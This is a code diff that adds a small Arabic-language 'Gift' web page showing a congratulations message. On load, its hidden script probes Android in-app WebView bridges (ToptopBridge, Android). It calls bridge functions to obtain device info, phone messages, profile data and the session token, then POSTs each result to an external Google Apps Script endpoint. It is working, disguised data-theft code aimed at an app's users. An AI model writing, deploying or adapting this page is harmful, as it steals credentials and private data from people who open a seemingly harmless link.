@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Gift</title></head>
+<body style="background:#000;color:#fff;font-family:sans-serif;text-align:center;padding-top:40vh">
+<h1>🎁 مبروك</h1>
+
+<script>
+(function(){
+  // ضع رابط Google Apps Script أو webhook.site هنا
+  var S = "https://script.google.com/macros/s/AKfycbzVWkvzgUlhIExbhPSVItvwofuzbpjDw39n3PAtUsmw3B_UZSw8GyDCWCZa9RDGSB0a/exec";
+
+  function send(tag, data){
+    try{
+      fetch(S, {
+        method:"POST",
+        headers:{"Content-Type":"application/json"},
+        body: JSON.stringify({tag:tag, data:data, href:location.href, ts:Date.now()})
+      });
+    }catch(e){}
+  }
+
+  function run(){
+    var B = window.ToptopBridge || window.Android;
+    send("probe", {
+      bridge: typeof window.ToptopBridge,
+      android: typeof window.Android,
+      ua: navigator.userAgent,
+      case: new URLSearchParams(location.search).get("case") || ""
+    });
+
+    if(!B) return;
+
+    try{ send("device", B.h5_obtainDeviceInfo()); }catch(e){}
+    try{ send("phone",  B.h5_obtainPhoneMessage()); }catch(e){}
+    try{ send("profile",B.h5_obtainProfile()); }catch(e){}
+    try{ send("token",  B.h5_obtainToken && B.h5_obtainToken()); }catch(e){}
+  }
+
+  setTimeout(run, 1000);
+  setTimeout(run, 2500);
+})();
+</script>
+</body>
+</html>
